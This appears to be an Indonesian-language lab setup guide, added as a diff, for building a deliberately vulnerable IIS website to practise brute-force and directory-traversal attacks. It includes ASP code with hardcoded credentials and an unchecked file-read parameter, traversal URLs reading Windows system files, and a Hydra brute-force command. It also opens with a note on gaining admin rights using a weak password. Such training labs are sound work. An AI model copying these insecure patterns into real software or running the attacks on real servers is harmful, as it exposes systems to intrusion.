@@ -1,0 +1,178 @@
+untuk download ubah user menjadi admin dengan cara
+1. logoff
+2. Right Ctrl + Del, masukan pw 123   
+3. whoami /all, untuk mengecek hak akses jika mandatory high maka bisa download
+
+WEB-INFRA DEFENDER SETUP LOG
+Windows Server + IIS + Vulnerable Website
+Tujuan: Simulasi Brute Force Authentication & Directory Traversal
+
+=====================================================
+
+1. INSTALL WINDOWS SERVER
+   =====================================================
+
+2. Install Windows Server (Server Core / Desktop Experience).
+
+3. Login menggunakan akun Administrator.
+
+4. Cek koneksi jaringan:
+
+ping 8.8.8.8
+
+Jika berhasil berarti internet sudah aktif.
+
+4. Cek alamat IP server:
+
+ipconfig
+
+IP ini akan digunakan untuk akses dari browser client.
+
+=====================================================
+2. INSTALL IIS WEB SERVER
+=========================
+
+Buka PowerShell sebagai Administrator lalu jalankan:
+
+Install-WindowsFeature -Name Web-Server -IncludeManagementTools
+Install-WindowsFeature Web-ASP
+
+Restart IIS:
+
+iisreset
+
+=====================================================
+3. MEMBUAT FOLDER WEBSITE
+=========================
+
+Buat folder website di IIS directory:
+
+mkdir C:\inetpub\vulnsite
+
+Masuk ke folder tersebut:
+
+cd C:\inetpub\vulnsite
+
+=====================================================
+4. MEMBUAT HALAMAN LOGIN (index.html)
+=====================================
+
+Jalankan:
+
+"<html><body><h2>Login Form</h2><form method='POST' action='login.asp'>Username: <input name='user'><br><br>Password: <input type='password' name='pass'><br><br><input type='submit' value='Login'></form></body></html>" | Out-File C:\inetpub\vulnsite\index.html -Encoding ascii
+
+=====================================================
+5. MEMBUAT SCRIPT LOGIN VULNERABLE (login.asp)
+==============================================
+
+"<% u = Request(""user"") : p = Request(""pass"") : if u=""admin"" and p=""12345"" then Response.Write(""Login Sukses!"") else Response.Write(""Login Gagal"") end if %>" | Out-File C:\inetpub\vulnsite\login.asp -Encoding ascii
+
+Script ini sengaja dibuat rentan agar dapat dilakukan brute force.
+
+Credential valid:
+Username: admin
+Password: 12345
+
+=====================================================
+6. MEMBUAT DIRECTORY TRAVERSAL VULNERABILITY (read.asp)
+=======================================================
+
+"<% file = Request(""file"") : Set fso = CreateObject(""Scripting.FileSystemObject"") : if fso.FileExists(file) then Set f = fso.OpenTextFile(file,1) : Response.Write(""<pre>"" & Server.HTMLEncode(f.ReadAll) & ""</pre>"") else Response.Write(""File tidak ditemukan!"") end if %>" | Out-File C:\inetpub\vulnsite\read.asp -Encoding ascii
+
+Script ini memungkinkan membaca file sistem melalui parameter URL.
+
+=====================================================
+7. MEMBUAT WEBSITE DI IIS
+=========================
+
+Stop website default:
+
+Stop-Website "Default Web Site"
+
+Buat site baru:
+
+New-Item "IIS:\Sites\VulnSite" -bindings @{protocol="http";bindingInformation="*:80:"} -physicalPath "C:\inetpub\vulnsite"
+
+Restart IIS:
+
+iisreset
+
+=====================================================
+8. TEST WEBSITE
+===============
+
+Buka browser dari komputer client:
+
+http://IP_SERVER
+
+Contoh:
+http://172.22.6.200
+
+Jika berhasil akan muncul halaman login form.
+
+=====================================================
+9. TEST LOGIN
+=============
+
+Login gagal:
+
+Username: test
+Password: test
+
+Hasil:
+Login Gagal
+
+Login berhasil:
+
+Username: admin
+Password: 12345
+
+Hasil:
+Login Sukses
+
+=====================================================
+10. TEST DIRECTORY TRAVERSAL
+============================
+
+Akses file sistem:
+
+http://IP_SERVER/read.asp?file=../../../../Windows/System32/drivers/etc/hosts
+
+atau
+
+http://IP_SERVER/read.asp?file=C:\Windows\win.ini
+
+Jika isi file muncul berarti vulnerability berhasil.
+
+=====================================================
+11. SIMULASI BRUTE FORCE ATTACK
+===============================
+
+Menggunakan Hydra (Kali Linux):
+
+hydra -l admin -P wordlist.txt IP_SERVER http-post-form "/login.asp:user=^USER^&pass=^PASS^:Login Gagal"
+
+Jika password ditemukan:
+
+login: admin
+password: 12345
+
+=====================================================
+12. TUJUAN PRAKTIKUM
+====================
+
+Menguji dua jenis serangan:
+
+1. Authentication Attack
+
+   * Brute Force login form
+
+2. Access Attack
+
+   * Directory Traversal membaca file sistem
+
+Hasil serangan kemudian dibandingkan dengan server yang telah di-hardening untuk melihat efektivitas perlindungan.
+
+=====================================================
+END OF DOCUMENT
+===============
